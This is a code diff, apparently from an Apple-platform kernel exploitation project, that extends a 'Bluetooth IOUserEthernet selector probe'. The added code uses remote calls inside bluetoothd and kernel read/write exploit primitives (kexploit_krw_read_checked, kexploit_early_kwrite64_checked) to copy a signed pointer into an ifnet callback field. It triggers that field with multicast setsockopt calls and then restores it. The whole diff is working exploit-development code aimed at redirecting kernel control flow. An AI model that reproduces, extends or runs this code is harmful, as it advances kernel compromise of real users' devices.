+    CND_SCHEMA12_SET("callbackConsumptionRequestLength",
+        @(sizeof(request)));
+    CND_SCHEMA12_SET("callbackConsumptionGroupHostOrder",
+        ([NSString stringWithFormat:@"0x%08x", multicastHostAddress]));
+    CND_SCHEMA12_SET("callbackConsumptionRequestShapeExact",
+        @(requestShapeExact));
+    CND_SCHEMA12_SET("callbackConsumptionIdenticalRequestEveryPhase", @YES);
+
+    uint64_t errnoAddress = requestShapeExact && beforeObservationExact &&
+        indexIdentityExact ? do_remote_call_stable(
+            CND_BT_BROKER_CALL_TIMEOUT_MS, "__error",
+            0, 0, 0, 0, 0, 0, 0, 0) : 0;
+    BOOL errnoAddressResolved = errnoAddress != 0 &&
+        remote_call_current_success();
+    CND_SCHEMA12_SET("callbackConsumptionRemoteErrnoAddressResolved",
+        @(errnoAddressResolved));
+
+    int socketFD = -1;
+    int socketErrno = 0;
+    BOOL socketCallHealthy = NO;
+    if (errnoAddressResolved) {
+        int zero = 0;
+        BOOL errnoCleared = remote_write(
+            errnoAddress, &zero, sizeof(zero));
+        uint64_t rawSocket = errnoCleared ? do_remote_call_stable(
+            CND_BT_BROKER_CALL_TIMEOUT_MS, "socket",
+            AF_INET, SOCK_DGRAM, 0, 0, 0, 0, 0, 0) : UINT64_MAX;
+        socketCallHealthy = errnoCleared && remote_call_current_success();
+        socketFD = CNDPhysicalBluetoothSelectorRemoteIntResult(rawSocket);
+        if (socketCallHealthy && socketFD < 0) {
+            (void)remote_read(errnoAddress, &socketErrno,
+                sizeof(socketErrno));
+        }
+    }
+    BOOL socketOpened = socketCallHealthy && socketFD >= 0;
+    CND_SCHEMA12_SET("callbackConsumptionRemoteSocketCallHealthy",
+        @(socketCallHealthy));
+    CND_SCHEMA12_SET("callbackConsumptionRemoteSocketFD", @(socketFD));
+    CND_SCHEMA12_SET("callbackConsumptionRemoteSocketErrno", @(socketErrno));
+    CND_SCHEMA12_SET("callbackConsumptionRemoteSocketOpened",
+        @(socketOpened));
+
+    BOOL preparationPassed = beforeObservationExact && indexIdentityExact &&
+        requestShapeExact && errnoAddressResolved && socketOpened;
+    CND_SCHEMA12_SET("callbackConsumptionPreparationPassed",
+        @(preparationPassed));
+
+    int baselineResult = -1;
+    int baselineErrno = 0;
+    BOOL baselineCall = preparationPassed &&
+        CNDPhysicalBluetoothSelectorRemoteSetSockOpt(
+            socketFD, IPPROTO_IP, MCAST_JOIN_GROUP,
+            requestAddress, sizeof(request), errnoAddress,
+            @"callbackConsumptionBaselineJoin", report,
+            &request, &baselineResult, &baselineErrno);
+    BOOL baselineExact = baselineCall && baselineResult == -1 &&
+        baselineErrno == EAFNOSUPPORT;
+    CND_SCHEMA12_SET("callbackConsumptionBaselineExact", @(baselineExact));
+
+    int baselineLeaveResult = -1;
+    int baselineLeaveErrno = 0;
+    BOOL baselineLeaveCall = baselineExact &&
+        CNDPhysicalBluetoothSelectorRemoteSetSockOpt(
+            socketFD, IPPROTO_IP, MCAST_LEAVE_GROUP,
+            requestAddress, sizeof(request), errnoAddress,
+            @"callbackConsumptionBaselineLeave", report,
+            &request, &baselineLeaveResult, &baselineLeaveErrno);
+    BOOL baselineMembershipAbsent = baselineLeaveCall &&
+        baselineLeaveResult == -1 &&
+        baselineLeaveErrno == EADDRNOTAVAIL;
+    CND_SCHEMA12_SET("callbackConsumptionBaselineMembershipAbsent",
+        @(baselineMembershipAbsent));
+
+    BOOL donorArmed = baselineExact && baselineMembershipAbsent &&
+        CNDPhysicalBluetoothSelectorArmSignedDonorCanary(canary, report);
+    CND_SCHEMA12_SET("callbackConsumptionCallbackFieldWriteAttempted",
+        @(canary && canary->writeAttempted));
+    CND_SCHEMA12_SET("callbackConsumptionKernelWriteAttempted",
+        @(canary && canary->writeAttempted));
+    CND_SCHEMA12_SET("callbackTriggerAttempted", @(donorArmed));
+    CND_SCHEMA12_SET("callbackInvocationAttempted", @(donorArmed));
+
+    int armedResult = -1;
+    int armedErrno = 0;
+    BOOL armedCall = donorArmed && remote_call_current_success() &&
+        CNDPhysicalBluetoothSelectorRemoteSetSockOpt(
+            socketFD, IPPROTO_IP, MCAST_JOIN_GROUP,
+            requestAddress, sizeof(request), errnoAddress,
+            @"callbackConsumptionArmedJoin", report,
+            &request, &armedResult, &armedErrno);
+    BOOL armedResultExact = armedCall && armedResult == 0 && armedErrno == 0;
+    CND_SCHEMA12_SET("callbackConsumptionArmedResultExact",
+        @(armedResultExact));
+
+    int armedLeaveResult = -1;
+    int armedLeaveErrno = 0;
+    BOOL armedLeaveCall = armedResultExact && remote_call_current_success() &&
+        CNDPhysicalBluetoothSelectorRemoteSetSockOpt(
+            socketFD, IPPROTO_IP, MCAST_LEAVE_GROUP,
+            requestAddress, sizeof(request), errnoAddress,
+            @"callbackConsumptionArmedLeave", report,
+            &request, &armedLeaveResult, &armedLeaveErrno);
+    BOOL armedLeaveExact = armedLeaveCall &&
+        armedLeaveResult == 0 && armedLeaveErrno == 0;
+    CND_SCHEMA12_SET("callbackConsumptionArmedLeaveExact",
+        @(armedLeaveExact));
+
+    int armedAbsenceResult = -1;
+    int armedAbsenceErrno = 0;
+    BOOL armedAbsenceCall = armedLeaveExact &&
+        remote_call_current_success() &&
+        CNDPhysicalBluetoothSelectorRemoteSetSockOpt(
+            socketFD, IPPROTO_IP, MCAST_LEAVE_GROUP,
+            requestAddress, sizeof(request), errnoAddress,
+            @"callbackConsumptionArmedAbsence", report,
+            &request, &armedAbsenceResult, &armedAbsenceErrno);
+    BOOL armedMembershipAbsent = armedAbsenceCall &&
+        armedAbsenceResult == -1 &&
+        armedAbsenceErrno == EADDRNOTAVAIL;
+    CND_SCHEMA12_SET("callbackConsumptionArmedMembershipAbsent",
+        @(armedMembershipAbsent));
+
+    /* This repair is not gated on RemoteCall health. Once the heap field may
+     * have changed, exact checked-KRW restoration happens before any further
+     * target-side action or local observation. */
+    BOOL immediateRestored = canary && canary->snapshotCaptured &&
+        CNDPhysicalBluetoothSelectorRestoreSignedDonorCanary(
+            canary, @"Immediate", report);
+    CND_SCHEMA12_SET("callbackFieldRestoredBeforePostRestoreTrigger",
+        @(immediateRestored));
+    CND_SCHEMA12_SET("callbackFieldRestoredBeforePostObservation",
+        @(immediateRestored));
+
+    int postRestoreResult = -1;
+    int postRestoreErrno = 0;
+    BOOL postRestoreCall = immediateRestored &&
+        remote_call_current_success() &&
+        CNDPhysicalBluetoothSelectorRemoteSetSockOpt(
+            socketFD, IPPROTO_IP, MCAST_JOIN_GROUP,
+            requestAddress, sizeof(request), errnoAddress,
+            @"callbackConsumptionPostRestoreJoin", report,
+            &request, &postRestoreResult, &postRestoreErrno);
+    BOOL postRestoreExact = postRestoreCall && postRestoreResult == -1 &&
+        postRestoreErrno == EAFNOSUPPORT;
+    CND_SCHEMA12_SET("callbackConsumptionPostRestoreExact",
+        @(postRestoreExact));
+
+    int postRestoreLeaveResult = -1;
+    int postRestoreLeaveErrno = 0;
+    BOOL postRestoreLeaveCall = postRestoreExact &&
+        remote_call_current_success() &&
+        CNDPhysicalBluetoothSelectorRemoteSetSockOpt(
+            socketFD, IPPROTO_IP, MCAST_LEAVE_GROUP,
+            requestAddress, sizeof(request), errnoAddress,
+            @"callbackConsumptionPostRestoreLeave", report,
+            &request, &postRestoreLeaveResult, &postRestoreLeaveErrno);
+    BOOL postRestoreMembershipAbsent = postRestoreLeaveCall &&
+        postRestoreLeaveResult == -1 &&
+        postRestoreLeaveErrno == EADDRNOTAVAIL;
+    CND_SCHEMA12_SET("callbackConsumptionPostRestoreMembershipAbsent",
+        @(postRestoreMembershipAbsent));
+
+    if (lifecycleTimeline != nil) {
+        [lifecycleTimeline addObject:
+            CNDPhysicalBluetoothSelectorCaptureLifecycleSample(
+                @"post-signed-donor-trigger", targetTask,
+                targetConnection, expectedInterfaceObject)];
+    }
+    NSDictionary<NSString *, id> *lookupAfter =
+        CNDPhysicalBluetoothSelectorCaptureIfnetLookupJoin(
+            @"after-signed-donor-trigger", expectedIfnet,
+            expectedBSDName);
+    CND_SCHEMA12_SET("callbackConsumptionIfnetLookupJoinAfter", lookupAfter);
+    BOOL lookupAfterExact = [lookupAfter[@"lookupJoinExact"] boolValue];
+    BOOL indexStable =
+        (uint16_t)[lookupAfter[@"ifIndex"] unsignedIntValue] == ifnetIndex;
+    BOOL parserAmbiguousAfter =
+        [lookupAfter[@"ifunitParserAmbiguous"] boolValue];
+    BOOL multicastFlagAfter =
+        [lookupAfter[@"ifFlagsMulticast"] boolValue];
+    BOOL pfInetBucketEmptyAfter =
+        [lookupAfter[@"pfInetProtocolBucketEmpty"] boolValue];
+    BOOL indexIdentityStable = lookupAfterExact && indexStable &&
+        parserAmbiguousAfter && multicastFlagAfter &&
+        pfInetBucketEmptyAfter;
+    CND_SCHEMA12_SET("callbackConsumptionIfnetLookupJoinExact",
+        @(lookupBeforeExact && lookupAfterExact));
+    CND_SCHEMA12_SET("callbackConsumptionIfIndexStable", @(indexStable));
+    CND_SCHEMA12_SET("callbackConsumptionIfunitParserAmbiguousAfter",
+        @(parserAmbiguousAfter));
+    CND_SCHEMA12_SET("callbackConsumptionMulticastFlagAfter",
+        @(multicastFlagAfter));
+    CND_SCHEMA12_SET("callbackConsumptionPFInetBucketEmptyAfter",
+        @(pfInetBucketEmptyAfter));
+    CND_SCHEMA12_SET("callbackConsumptionIndexIdentityStable",
+        @(indexIdentityStable));
+
+    int socketCloseResult = -1;
+    BOOL socketCloseCallHealthy = NO;
+    if (socketOpened && remote_call_current_success()) {
+        uint64_t rawClose = do_remote_call_stable(
+            CND_BT_BROKER_CALL_TIMEOUT_MS, "close",
+            (uint64_t)(uint32_t)socketFD, 0, 0, 0, 0, 0, 0, 0);
+        socketCloseCallHealthy = remote_call_current_success();
+        socketCloseResult =
+            CNDPhysicalBluetoothSelectorRemoteIntResult(rawClose);
+    }
+    BOOL socketClosed = socketOpened && socketCloseCallHealthy &&
+        socketCloseResult == 0;
+    CND_SCHEMA12_SET("callbackConsumptionRemoteSocketCloseCallHealthy",
+        @(socketCloseCallHealthy));
+    CND_SCHEMA12_SET("callbackConsumptionRemoteSocketCloseResult",
+        @(socketCloseResult));
+    CND_SCHEMA12_SET("callbackConsumptionRemoteSocketClosed",
+        @(socketClosed));
+
+    NSMutableDictionary<NSString *, id> *postObservation =
+        [NSMutableDictionary dictionary];
+    BOOL postObserved = immediateRestored &&
+        CNDPhysicalBluetoothSelectorObserveCreatedInterfaceCallback(
+            expectedRegistryID, expectedBSDName, callerPID,
+            CNDPhysicalBluetoothSelectorStaticEtherCheckMulti +
+                g_kernel_slide,
+            @"stock-ether-check-multi", postObservation, NULL, NULL);
+    CND_SCHEMA12_SET("callbackConsumptionPostObservation", postObservation);
+    NSString *afterIfnet = postObservation[
+        @"createdInterfaceObservationBackingIfnet"];
+    NSString *afterField = postObservation[
+        @"createdInterfaceObservationCheckMultiField"];
+    NSString *afterRaw = postObservation[
+        @"createdInterfaceObservationCheckMultiRaw"];
+    NSString *afterTarget = postObservation[
+        @"createdInterfaceObservationCheckMultiTarget"];
+    BOOL ifnetStable = postObserved && [beforeIfnet isEqual:afterIfnet];
+    BOOL fieldStable = postObserved && [beforeField isEqual:afterField];
+    BOOL rawStable = postObserved && [beforeRaw isEqual:afterRaw];
+    BOOL targetStable = postObserved && [beforeTarget isEqual:afterTarget];
+    CND_SCHEMA12_SET("callbackConsumptionPostObservationPassed",
+        @(postObserved));
+    CND_SCHEMA12_SET("callbackConsumptionIfnetStable", @(ifnetStable));
+    CND_SCHEMA12_SET("callbackConsumptionCheckMultiFieldStable",
+        @(fieldStable));
+    CND_SCHEMA12_SET("callbackConsumptionCheckMultiRawStable", @(rawStable));
+    CND_SCHEMA12_SET("callbackConsumptionCheckMultiTargetStable",
+        @(targetStable));
+
+    BOOL donorGuardsStable = canary &&
+        CNDPhysicalBluetoothSelectorReadDonorGuards(
+            canary, @"AfterConsumption", report);
+    BOOL postObservationCleanupComplete =
+        ![postObservation[@"createdInterfaceObservationAttempted"]
+            boolValue] ||
+        [postObservation[@"createdInterfaceObservationServiceReleased"]
+            boolValue];
+    BOOL membershipCleanupComplete = !armedResultExact ||
+        armedMembershipAbsent || socketClosed;
+    BOOL cleanupComplete = immediateRestored &&
+        membershipCleanupComplete && (!socketOpened || socketClosed) &&
+        postObservationCleanupComplete;
+    BOOL consumptionProved = preparationPassed && baselineExact &&
+        baselineMembershipAbsent && donorArmed && armedResultExact &&
+        armedLeaveExact && armedMembershipAbsent && immediateRestored &&
+        postRestoreExact && postRestoreMembershipAbsent &&
+        indexIdentityStable && socketClosed && postObserved &&
+        ifnetStable && fieldStable && rawStable && targetStable &&
+        donorGuardsStable && cleanupComplete;
+    CND_SCHEMA12_SET("callbackConsumptionMembershipCleanupComplete",
+        @(membershipCleanupComplete));
+    CND_SCHEMA12_SET("callbackConsumptionPostObservationCleanupComplete",
+        @(postObservationCleanupComplete));
+    CND_SCHEMA12_SET("callbackConsumptionDonorGuardsStable",
+        @(donorGuardsStable));
+    CND_SCHEMA12_SET("callbackConsumptionCleanupComplete",
+        @(cleanupComplete));
+    CND_SCHEMA12_SET("callbackConsumptionProved", @(consumptionProved));
+    CND_SCHEMA12_SET("callbackConsumptionEvidenceClass",
+        consumptionProved ? @"physical-proved" : @"physical-negative");
+#undef CND_SCHEMA12_SET
+    return consumptionProved;
+}
+
 static BOOL CNDPhysicalBluetoothSelectorAuthorizationGate(
     NSMutableDictionary<NSString *, id> *report)
 {
@@ -3583,10 +4063,10 @@ CNDPhysicalBluetoothIOUserEthernetSelectorProbeRunOnce(void)
     NSData *macData = [NSData dataWithBytes:mac length:sizeof(mac)];
     NSMutableDictionary<NSString *, id> *report = [@{
         @"schema": @CND_BT_SELECTOR_SCHEMA,
-        @"schemaVersion": @11,
+        @"schemaVersion": @12,
         @"evidenceClass": @"implemented",
         @"claimScope":
-            @"bounded bluetoothd selector-0 producer-source mutation window, immediate exact source restoration, chosen existing ENOEXEC BTI callback observation, exact-ifindex EINVAL/ENOEXEC consumption differential, and connection-close teardown only",
+            @"bounded bluetoothd selector-0 stock interface creation, exact existing IA/0xe4fe signed-donor transplant into one mutable ifnet callback field, identical AF_INET EAFNOSUPPORT/success/EAFNOSUPPORT discriminator, exact field restoration, and connection-close teardown only",
         @"productType": CNDPhysicalBluetoothBrokerSysctlString("hw.machine"),
         @"productBuildVersion": CNDPhysicalBluetoothBrokerSysctlString(
             "kern.osversion"),
@@ -3618,9 +4098,9 @@ CNDPhysicalBluetoothIOUserEthernetSelectorProbeRunOnce(void)
         @"kernelReadUsedDirectlyByProbe": @YES,
         @"kernelReadAPI": @"kexploit_krw_read_checked",
         @"kernelWriteUsedDirectlyByProbe": @YES,
-        @"kernelWriteAPI": @"kexploit_early_kwrite32bytes_checked",
+        @"kernelWriteAPI": @"kexploit_early_kwrite64_checked",
         @"kernelWriteScope":
-            @"one aligned 32-byte callback-source region; first qword changed for one selector call; full region restored",
+            @"one mutable ifnet+0x2a8 callback qword; existing signed donor copied for one bounded trigger window; original qword restored exactly",
         @"lifecycleTimelineReadOnly": @YES,
         @"lifecycleTimelinePhysicalRunCompleted": @NO,
         @"lifecycleTimelineClaimedTransition": @NO,
@@ -3630,16 +4110,17 @@ CNDPhysicalBluetoothIOUserEthernetSelectorProbeRunOnce(void)
         @"callbackConsumptionAttempted": @NO,
         @"callbackConsumptionProved": @NO,
         @"callbackTriggerAttempted": @NO,
-        @"callbackFieldReadOnly": @YES,
+        @"callbackFieldReadOnly": @NO,
         @"callbackFieldWriteAttempted": @NO,
         @"callbackInvocationAttempted": @NO,
         @"ioctlAttempted": @NO,
         @"gotMutationAttempted": @NO,
+        @"protectedStaticMutationAttempted": @NO,
         @"callbackSourceMutationAttempted": @NO,
-        @"callbackSourceMutationMaxArmWrites": @1,
-        @"callbackSourceRestoreMaxWritesPerPhase": @3,
-        @"callbackSourceImmediateReadbackExact": @NO,
-        @"callbackSourceFinalReadbackExact": @NO,
+        @"callbackFieldMutationMaxArmWrites": @1,
+        @"callbackFieldRestoreMaxWritesPerPhase": @3,
+        @"callbackFieldImmediateReadbackExact": @NO,
+        @"callbackFieldFinalReadbackExact": @NO,
         @"providerUsed": @NO,
         @"forgedTaskPortUsed": @NO,
         @"newExecutableMappingUsed": @NO,
@@ -3726,9 +4207,11 @@ CNDPhysicalBluetoothIOUserEthernetSelectorProbeRunOnce(void)
     NSString *createdRegistryID = nil;
     NSString *createdBSDName = nil;
     NSString *createdMACAddress = nil;
+    NSString *observedRawString = nil;
+    uint64_t observedStockRaw = 0;
     NSArray<NSDictionary<NSString *, id> *> *interfacesAfter = @[];
     NSArray<NSDictionary<NSString *, id> *> *createdCandidates = @[];
-    CNDPhysicalBluetoothSelectorChosenCallbackCanary chosenCallbackCanary = {0};
+    CNDPhysicalBluetoothSelectorSignedDonorCanary signedDonorCanary = {0};
     NSString *failureStage = @"identity-bootstrap";
 
     CNDPhysicalBluetoothBrokerStateHandshake *bootstrapProvoker =
@@ -3966,20 +4449,6 @@ CNDPhysicalBluetoothIOUserEthernetSelectorProbeRunOnce(void)
         goto cleanup;
     }
 
-    failureStage = @"chosen-callback-source-preflight";
-    if (!CNDPhysicalBluetoothSelectorPrepareChosenCallbackCanary(
-            &chosenCallbackCanary, report)) {
-        goto cleanup;
-    }
-    report[@"callbackSourceMutationWindow"] =
-        @"one selector-0 call only; full 32-byte source region restored before cookie readback, registry polling, callback observation, or trigger";
-
-    failureStage = @"chosen-callback-source-arm";
-    if (!CNDPhysicalBluetoothSelectorArmChosenCallbackCanary(
-            &chosenCallbackCanary, report)) {
-        goto cleanup;
-    }
-
     uint64_t registerArguments[CND_REMOTE_CALL_REGISTER_ARGUMENT_COUNT] = {
         remoteConnection,
         0,
@@ -3997,18 +4466,7 @@ CNDPhysicalBluetoothIOUserEthernetSelectorProbeRunOnce(void)
         (kern_return_t)do_remote_call_stable_with_stack_args(
             CND_BT_BROKER_CALL_TIMEOUT_MS, "IOConnectCallMethod",
             registerArguments, stackArguments, 2);
-    BOOL callbackSourceRestoredBeforeObservation =
-        CNDPhysicalBluetoothSelectorRestoreChosenCallbackCanary(
-            &chosenCallbackCanary, @"Immediate", report);
-    report[@"callbackSourceRestoredBeforeRemoteReadback"] = @(
-        callbackSourceRestoredBeforeObservation);
-    report[@"callbackSourceRestoredBeforeInterfaceObservation"] = @(
-        callbackSourceRestoredBeforeObservation);
-    report[@"callbackSourceRestoredBeforeCallbackTrigger"] = @(
-        callbackSourceRestoredBeforeObservation);
     report[@"selectorResult"] = @(selectorResult);
-    failureStage = @"chosen-callback-source-immediate-restore";
-    if (!callbackSourceRestoredBeforeObservation) goto cleanup;
 
     uint64_t controllerCookie = remote_read64(controllerCookieAddress);
     uint32_t scalarCountAfter = 0;
@@ -4101,15 +4559,16 @@ CNDPhysicalBluetoothIOUserEthernetSelectorProbeRunOnce(void)
     failureStage = @"interface-creation-observation";
     if (!interfaceCreated) goto cleanup;
 
-    BOOL chosenCallbackObserved =
+    BOOL stockCallbackObserved =
         CNDPhysicalBluetoothSelectorObserveCreatedInterfaceCallback(
             controllerCookie, createdBSDName, callerPID,
-            chosenCallbackCanary.chosenTarget,
-            @"chosen-existing-bti-return-enoexec",
+            CNDPhysicalBluetoothSelectorStaticEtherCheckMulti +
+                g_kernel_slide,
+            @"stock-ether-check-multi",
             report,
             &observedInterfaceObject, &observedBackingIfnet);
-    failureStage = @"chosen-callback-observation";
-    if (!chosenCallbackObserved) goto cleanup;
+    failureStage = @"stock-callback-observation";
+    if (!stockCallbackObserved) goto cleanup;
 
     postInterfaceSample = [CNDPhysicalBluetoothSelectorCaptureLifecycleSample(
         @"post-interface-observation", targetTask, remoteConnection,
@@ -4128,41 +4587,55 @@ CNDPhysicalBluetoothIOUserEthernetSelectorProbeRunOnce(void)
     failureStage = @"lifecycle-post-interface";
     if (!lifecyclePostInterfaceExact) goto cleanup;
 
-    BOOL chosenCallbackConsumed =
-        CNDPhysicalBluetoothSelectorConsumeChosenCallback(
+    observedRawString = [report[
+        @"createdInterfaceObservationCheckMultiRaw"]
+        isKindOfClass:NSString.class]
+        ? report[@"createdInterfaceObservationCheckMultiRaw"] : @"";
+    observedStockRaw = strtoull(
+        observedRawString.UTF8String ?: "", NULL, 0);
+    failureStage = @"signed-donor-preflight";
+    if (!CNDPhysicalBluetoothSelectorPrepareSignedDonorCanary(
+            &signedDonorCanary, observedBackingIfnet,
+            observedStockRaw, report)) {
+        goto cleanup;
+    }
+    report[@"callbackFieldMutationWindow"] =
+        @"one exact AF_INET join/leave discriminator only; checked restoration precedes every post-armed target action";
+
+    BOOL signedDonorCallbackConsumed =
+        CNDPhysicalBluetoothSelectorConsumeSignedDonorCallback(
             remoteScratch, controllerCookie, createdBSDName, nonce,
-            callerPID, chosenCallbackCanary.chosenTarget,
-            @"chosen-existing-bti-return-enoexec",
-            targetTask, remoteConnection,
+            callerPID, targetTask, remoteConnection,
             observedInterfaceObject, observedBackingIfnet,
+            &signedDonorCanary,
             lifecycleTimeline, report);
-    failureStage = @"chosen-callback-consumption";
-    if (!chosenCallbackConsumed) goto cleanup;
+    failureStage = @"signed-donor-callback-consumption";
+    if (!signedDonorCallbackConsumed) goto cleanup;
     failureStage = @"cleanup";
 
 cleanup: {
         /* This verification is deliberately first and uses only the shared
          * checked KRW owner.  It does not depend on RemoteCall still being
-         * healthy, so every post-arm failure path repairs the complete source
-         * region before target-side teardown continues. */
-        BOOL callbackSourceFinalRestored =
-            !chosenCallbackCanary.writeAttempted;
-        if (chosenCallbackCanary.snapshotCaptured) {
-            callbackSourceFinalRestored =
-                CNDPhysicalBluetoothSelectorRestoreChosenCallbackCanary(
-                    &chosenCallbackCanary, @"Final", report);
+         * healthy, so every post-arm failure path repairs the mutable heap
+         * callback field before target-side teardown continues. */
+        BOOL callbackFieldFinalRestored =
+            !signedDonorCanary.writeAttempted;
+        if (signedDonorCanary.snapshotCaptured) {
+            callbackFieldFinalRestored =
+                CNDPhysicalBluetoothSelectorRestoreSignedDonorCanary(
+                    &signedDonorCanary, @"Final", report);
         }
-        BOOL callbackSourceCleanupComplete =
-            !chosenCallbackCanary.writeAttempted ||
-                callbackSourceFinalRestored;
-        report[@"callbackSourceMutationWriteAttempted"] = @(
-            chosenCallbackCanary.writeAttempted);
-        report[@"callbackSourceImmediateRestored"] = @(
-            chosenCallbackCanary.immediateRestored);
-        report[@"callbackSourceFinalRestored"] = @(
-            callbackSourceFinalRestored);
-        report[@"callbackSourceCleanupComplete"] = @(
-            callbackSourceCleanupComplete);
+        BOOL callbackFieldCleanupComplete =
+            !signedDonorCanary.writeAttempted ||
+                callbackFieldFinalRestored;
+        report[@"callbackFieldWriteAttempted"] = @(
+            signedDonorCanary.writeAttempted);
+        report[@"callbackFieldImmediateRestored"] = @(
+            signedDonorCanary.immediateRestored);
+        report[@"callbackFieldFinalRestored"] = @(
+            callbackFieldFinalRestored);
+        report[@"callbackFieldCleanupComplete"] = @(
+            callbackFieldCleanupComplete);
 
         if (targetTask != 0 && MACH_PORT_VALID(remoteConnection)) {
             [lifecycleTimeline addObject:
@@ -4278,40 +4751,45 @@ cleanup: {
             connectionClose == KERN_SUCCESS && interfaceRemovalVerified &&
             serviceRelease == KERN_SUCCESS && scratchUnmap == 0 &&
             destroyResult == 0 && remoteSessionClosed &&
-            callbackSourceCleanupComplete &&
+            callbackFieldCleanupComplete &&
             callbackObservationCleanupComplete &&
             (![report[@"callbackConsumptionAttempted"] boolValue] ||
                 [report[@"callbackConsumptionCleanupComplete"] boolValue]) &&
             getpid() == callerPID;
         BOOL lifecycleProved = effectProved && cleanupComplete;
-        BOOL chosenCallbackSourceProved =
-            chosenCallbackCanary.snapshotCaptured &&
-            chosenCallbackCanary.armed &&
-            chosenCallbackCanary.immediateRestored &&
-            callbackSourceFinalRestored &&
-            [report[@"callbackSourceProducerExact"] boolValue] &&
-            [report[@"callbackSourceChosenInstructionsExact"] boolValue];
-        BOOL chosenCallbackProved = lifecycleProved &&
-            chosenCallbackSourceProved &&
-            [report[@"createdInterfaceExpectedCheckMultiObserved"] boolValue];
-        BOOL chosenCallbackConsumptionProved = chosenCallbackProved &&
+        BOOL signedDonorSourceProved =
+            signedDonorCanary.snapshotCaptured &&
+            signedDonorCanary.armed &&
+            signedDonorCanary.immediateRestored &&
+            callbackFieldFinalRestored &&
+            [report[@"callbackConsumerInstructionsExact"] boolValue] &&
+            [report[@"callbackDonorPointerExact"] boolValue] &&
+            [report[@"callbackDonorInstructionsExact"] boolValue] &&
+            [report[@"callbackDonorDispatchSlotIdle"] boolValue];
+        BOOL signedDonorCallbackProved = lifecycleProved &&
+            signedDonorSourceProved &&
+            [report[@"createdInterfaceStockCheckMultiObserved"] boolValue];
+        BOOL signedDonorCallbackConsumptionProved =
+            signedDonorCallbackProved &&
             [report[@"callbackConsumptionProved"] boolValue];
         report[@"selectorZeroInterfaceCreationProved"] = @(effectProved);
         report[@"cleanupComplete"] = @(cleanupComplete);
         report[@"bluetoothIOUserEthernetSelectorZeroLifecycleProved"] = @(
             lifecycleProved);
-        report[@"bluetoothIOUserEthernetSelectorZeroStockCallbackLifecycleProved"] = @NO;
+        report[@"bluetoothIOUserEthernetSelectorZeroStockCallbackLifecycleProved"] = @(
+            lifecycleProved &&
+            [report[@"createdInterfaceStockCheckMultiObserved"] boolValue]);
         report[@"bluetoothIOUserEthernetSelectorZeroStockCallbackConsumptionLifecycleProved"] = @NO;
-        report[@"bluetoothIOUserEthernetSelectorZeroChosenPCSourceProved"] = @(
-            chosenCallbackSourceProved);
-        report[@"bluetoothIOUserEthernetSelectorZeroChosenPCCallbackLifecycleProved"] = @(
-            chosenCallbackProved);
-        report[@"bluetoothIOUserEthernetSelectorZeroChosenPCCallbackConsumptionLifecycleProved"] = @(
-            chosenCallbackConsumptionProved);
-        if (chosenCallbackConsumptionProved) {
+        report[@"bluetoothIOUserEthernetSelectorZeroSignedDonorSourceProved"] = @(
+            signedDonorSourceProved);
+        report[@"bluetoothIOUserEthernetSelectorZeroSignedDonorChosenPCCallbackLifecycleProved"] = @(
+            signedDonorCallbackProved);
+        report[@"bluetoothIOUserEthernetSelectorZeroSignedDonorChosenPCCallbackConsumptionLifecycleProved"] = @(
+            signedDonorCallbackConsumptionProved);
+        if (signedDonorCallbackConsumptionProved) {
             report[@"evidenceClass"] = @"physical-proved";
             report[@"result"] =
-                @"physical-bluetooth-iouserethernet-selector-zero-chosen-pc-callback-consumption-lifecycle-proved";
+                @"physical-bluetooth-iouserethernet-selector-zero-signed-donor-chosen-pc-callback-consumption-lifecycle-proved";
             report[@"failureStage"] = @"";
         } else {
             report[@"evidenceClass"] = @"physical-negative";
@@ -4319,20 +4797,20 @@ cleanup: {
                 report[@"result"] = cleanupComplete
                     ? @"failed-remotecall-bootstrap-liveness"
                     : @"failed-remotecall-bootstrap-liveness-cleanup";
-            } else if (chosenCallbackProved &&
+            } else if (signedDonorCallbackProved &&
                 ![report[@"callbackConsumptionProved"] boolValue]) {
                 report[@"result"] =
                     [report[@"callbackConsumptionCleanupComplete"] boolValue]
-                    ? @"failed-bluetooth-iouserethernet-chosen-pc-callback-consumption"
-                    : @"failed-bluetooth-iouserethernet-chosen-pc-callback-consumption-cleanup";
-            } else if (lifecycleProved && chosenCallbackSourceProved &&
-                ![report[@"createdInterfaceExpectedCheckMultiObserved"]
+                    ? @"failed-bluetooth-iouserethernet-signed-donor-callback-consumption"
+                    : @"failed-bluetooth-iouserethernet-signed-donor-callback-consumption-cleanup";
+            } else if (lifecycleProved && signedDonorSourceProved &&
+                ![report[@"createdInterfaceStockCheckMultiObserved"]
                     boolValue]) {
                 report[@"result"] =
-                    @"failed-bluetooth-iouserethernet-chosen-pc-callback-observation";
-            } else if (!callbackSourceCleanupComplete) {
+                    @"failed-bluetooth-iouserethernet-stock-callback-observation";
+            } else if (!callbackFieldCleanupComplete) {
                 report[@"result"] =
-                    @"failed-bluetooth-iouserethernet-chosen-pc-source-cleanup";
+                    @"failed-bluetooth-iouserethernet-callback-field-cleanup";
             } else {
                 report[@"result"] = cleanupComplete
                     ? @"failed-bluetooth-iouserethernet-selector-zero"
@@ -4374,7 +4852,7 @@ void CNDPhysicalBluetoothIOUserEthernetSelectorProbeRun(
             &gCNDPhysicalBluetoothSelectorProbeRunning, 0, 1)) {
         NSDictionary *report = @{
             @"schema": @CND_BT_SELECTOR_SCHEMA,
-            @"schemaVersion": @11,
+            @"schemaVersion": @12,
             @"evidenceClass": @"not-run",
             @"result": @"refused-already-running",
         };
